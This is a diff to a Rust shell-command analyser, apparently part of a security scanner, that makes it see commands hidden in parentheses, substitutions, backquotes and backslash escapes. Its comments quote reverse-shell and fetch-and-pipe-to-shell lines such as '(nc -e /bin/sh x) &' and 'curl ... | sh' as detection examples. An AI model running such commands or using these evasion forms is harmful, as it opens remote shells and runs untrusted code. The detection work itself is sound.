@@ -130,25 +130,23 @@ pub fn program_words(cmd: &str) -> Vec<String> {
         "source", ".",
     ];
     let mut out = Vec::new();
-    let mut expect = true;
-    for word in split_quoted(cmd) {
-        if matches!(word.as_str(), "&&" | "||" | ";" | "|" | "&") {
-            expect = true;
-            continue;
+    // each command of the line, also in parentheses and substitutions (`(sh /run/user/x)`)
+    for segment in segments(cmd) {
+        let mut expect = true;
+        for word in segment.words {
+            // options and NAME=value settings come between a wrapper and its program
+            if !expect || word.starts_with('-') || (word.contains('=') && !word.starts_with('/')) {
+                continue;
+            }
+            // sh -c "program arguments"
+            if word.contains(char::is_whitespace) && !word.starts_with('/') {
+                out.extend(program_words(&word));
+                expect = false;
+                continue;
+            }
+            expect = WRAPPERS.contains(&crate::procinfo::basename(&word));
+            out.push(word);
         }
-        // options and NAME=value settings come between a wrapper and its program
-        if !expect || word.starts_with('-') || (word.contains('=') && !word.starts_with('/')) {
-            continue;
-        }
-        // sh -c "program arguments"
-        if word.contains(char::is_whitespace) && !word.starts_with('/') {
-            out.extend(program_words(&word));
-            expect = false;
-            continue;
-        }
-        let word = word.trim_end_matches(';').to_string();
-        expect = WRAPPERS.contains(&crate::procinfo::basename(&word));
-        out.push(word);
     }
     out
 }
@@ -217,28 +215,58 @@ fn segments(line: &str) -> Vec<Segment> {
 }
 
 /// The one reader of words for [`segments`] and [`split_quoted`]: a quote (`"` or `'`) holds spaces
-/// and is taken away, and nothing else is special (no backslash, no substitution). With
-/// `operators`, the line is also split into commands at `;`, `&&`, `||`, `&` and `|`; without, all
-/// its words are one command. (`substitution::commands` reads a line as the shell does, backslashes
-/// and substitutions included, and `redact::split` keeps the quotes and where each word stands: they
-/// answer other questions, and read some lines differently on purpose.)
+/// and is taken away. Without `operators`, nothing else is special (no backslash, no substitution)
+/// and all the line's words are one command. With `operators`, the line is also split into commands
+/// at `;`, `&&`, `||`, `&` and `|`, and at `(`, `)`, `$(` and backquotes outside single quotes (in
+/// double quotes only `$(` and backquotes start a command), so that `(nc -e /bin/sh x) &` and
+/// `x=$(python3 -c …)` are read as written out; a backslash outside quotes keeps the next character
+/// as it is (`py\thon3` is `python3`), and a run of `!` before a command's first word is left out.
+/// (`substitution::commands` reads a line as the shell does, and `redact::split` keeps the quotes and
+/// where each word stands: they answer other questions, and read some lines differently on purpose.)
 fn shell_words(line: &str, operators: bool) -> Vec<Segment> {
     let mut out = Vec::new();
     let mut words: Vec<String> = Vec::new();
     let mut cur = String::new();
     let mut quote: Option<char> = None;
     let mut piped_next = false;
+    // the substitutions and parentheses open here: what closes each, and whether a double quote
+    // goes on after it
+    let mut open: Vec<(char, bool)> = Vec::new();
     let mut chars = line.chars().peekable();
     let end_word = |words: &mut Vec<String>, cur: &mut String| {
         if !cur.is_empty() {
             words.push(std::mem::take(cur));
         }
     };
+    let end_command = |out: &mut Vec<Segment>, words: &mut Vec<String>, cur: &mut String, piped: bool| {
+        end_word(words, cur);
+        if let Some(first) = words.first_mut() {
+            let bare = first.trim_start_matches('!');
+            if !bare.is_empty() && bare.len() != first.len() {
+                *first = bare.to_string();
+            }
+            out.push(Segment { words: std::mem::take(words), piped });
+        }
+    };
     while let Some(c) = chars.next() {
         match quote {
+            Some('"') if operators && (c == '`' || c == '$' && chars.peek() == Some(&'(')) => {
+                if c == '$' {
+                    chars.next();
+                }
+                end_command(&mut out, &mut words, &mut cur, piped_next);
+                piped_next = false;
+                open.push((if c == '`' { '`' } else { ')' }, true));
+                quote = None;
+            }
             Some(q) if c == q => quote = None,
             Some(_) => cur.push(c),
             None if c == '"' || c == '\'' => quote = Some(c),
+            None if operators && c == '\\' => {
+                if let Some(next) = chars.next().filter(|n| *n != '\n') {
+                    cur.push(next);
+                }
+            }
             None if c.is_whitespace() => end_word(&mut words, &mut cur),
             None if operators && (c == '|' || c == ';' || c == '&') => {
                 end_word(&mut words, &mut cur);
@@ -248,17 +276,30 @@ fn shell_words(line: &str, operators: bool) -> Vec<Segment> {
                     chars.next();
                 }
                 if !words.is_empty() {
-                    out.push(Segment { words: std::mem::take(&mut words), piped: piped_next });
+                    end_command(&mut out, &mut words, &mut cur, piped_next);
                 }
                 piped_next = pipe;
+            }
+            None if operators && (c == '(' || c == ')' || c == '`' || c == '$' && chars.peek() == Some(&'(')) => {
+                if c == '$' {
+                    chars.next();
+                }
+                end_command(&mut out, &mut words, &mut cur, piped_next);
+                piped_next = false;
+                let closes = open.last().is_some_and(|(closer, _)| *closer == c);
+                if closes {
+                    let (_, in_double) = open.pop().unwrap_or((c, false));
+                    if in_double {
+                        quote = Some('"');
+                    }
+                } else if c != ')' {
+                    open.push((if c == '`' { '`' } else { ')' }, false));
+                }
             }
             None => cur.push(c),
         }
     }
-    end_word(&mut words, &mut cur);
-    if !words.is_empty() {
-        out.push(Segment { words, piped: piped_next });
-    }
+    end_command(&mut out, &mut words, &mut cur, piped_next);
     out
 }
 
@@ -855,7 +896,7 @@ fn files_written(line: &str) -> Vec<String> {
         // `2>&1` and `>&2` write no file
         if !after.starts_with('&') {
             let word: String =
-                after.trim_start().chars().take_while(|c| !c.is_whitespace() && !";|&<>".contains(*c)).collect();
+                after.trim_start().chars().take_while(|c| !c.is_whitespace() && !";|&<>)`".contains(*c)).collect();
             out.push(word.trim_matches(|c| c == '"' || c == '\'').to_string());
         }
         rest = &rest[at + 1..];
@@ -1010,7 +1051,9 @@ pub fn analyze_command(cmd: &str, cfg: &Config) -> Vec<CmdIssue> {
         add(Severity::Critical, "uses /dev/tcp or /dev/udp (bash networking, typical reverse shell)");
     }
     // quotes around words must not hide them: sh -c 'curl ... | sh'
-    let tokens: Vec<&str> = cmd.split_whitespace().map(|t| t.trim_matches(|c| c == '\'' || c == '"')).collect();
+    // and parentheses or backquotes must not hide a command either: `(nc -e /bin/sh x) &`, `$(curl x)`
+    let opened = cmd.replace("$(", " ; ").replace(['(', ')', '`'], " ; ");
+    let tokens: Vec<&str> = opened.split_whitespace().map(|t| t.trim_matches(|c| c == '\'' || c == '"')).collect();
     let has_tool = |names: &[&str]| tokens.iter().any(|t| names.contains(&crate::procinfo::basename(t)));
     // the options must be netcat's own: "sh -c 'echo x | nc -U socket | sh'" gives -c to the shell
     // (cloud-init writes its units like that)
